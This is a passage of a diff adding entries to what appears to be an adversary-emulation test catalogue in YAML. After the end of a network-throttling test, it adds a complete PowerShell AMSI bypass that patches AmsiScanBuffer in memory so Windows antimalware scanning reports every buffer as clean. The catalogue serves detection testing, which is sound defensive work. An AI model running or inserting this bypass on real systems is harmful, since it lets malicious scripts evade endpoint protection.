+      description: Name of the process to throttle
+    throttle_rate:
+      type: integer
+      default: '8'
+      description: Bandwidth limit in bits per second
+    net_qos_policy_name:
+      type: string
+      default: CyberSecurityAgentThrottlingTest
+      description: Name of the Network QoS Policy to create then delete
+- name: AMSI Bypass - Patching AmsiScanBuffer
+  description: 'Patches AmsiScanBuffer in memory using P/Invoke to resolve the function
+    address via
+
+    GetModuleHandle/GetProcAddress, then overwrites the prologue with instructions
+    that
+
+    return AMSI_RESULT_CLEAN immediately (mov al, 1; ret).
+
+
+    Reference: https://i.blackhat.com/briefings/asia/2018/asia-18-Tal-Liberman-Documenting-the-Undocumented-The-Rise-and-Fall-of-AMSI.pdf'
+  command: "Add-Type -MemberDefinition @'\n  [DllImport(\"kernel32.dll\")]\n  public\
+    \ static extern IntPtr GetModuleHandle(string lpModuleName);\n\n  [DllImport(\"\
+    kernel32.dll\")]\n  public static extern IntPtr GetProcAddress(IntPtr hModule,\
+    \ string procName);\n\n  [DllImport(\"kernel32.dll\")]\n  public static extern\
+    \ bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out\
+    \ uint lpflOldProtect);\n'@ -Name \"Win32\" -Namespace \"AMSI\"\n\n$hAmsi = [AMSI.Win32]::GetModuleHandle(\"\
+    amsi.dll\")\n$addr = [AMSI.Win32]::GetProcAddress($hAmsi, \"AmsiScanBuffer\")\n\
+    \n$oldProtect = 0\nif ([IntPtr]::Size -eq 8) {\n  $patch = [byte[]]@(0xB0, 0x01,\
+    \ 0xC3)\n} else {\n  $patch = [byte[]]@(0xB0, 0x01, 0xC2, 0x18, 0x00)\n}\n\n[AMSI.Win32]::VirtualProtect($addr,\
+    \ [UIntPtr]::new($patch.Length), 0x40, [ref]$oldProtect) | Out-Null\n[System.Runtime.InteropServices.Marshal]::Copy($patch,\
+    \ 0, $addr, $patch.Length)\n[AMSI.Win32]::VirtualProtect($addr, [UIntPtr]::new($patch.Length),\
+    \ $oldProtect, [ref]$oldProtect) | Out-Null\n"
+  cleanup: ''
+  input_arguments: {}
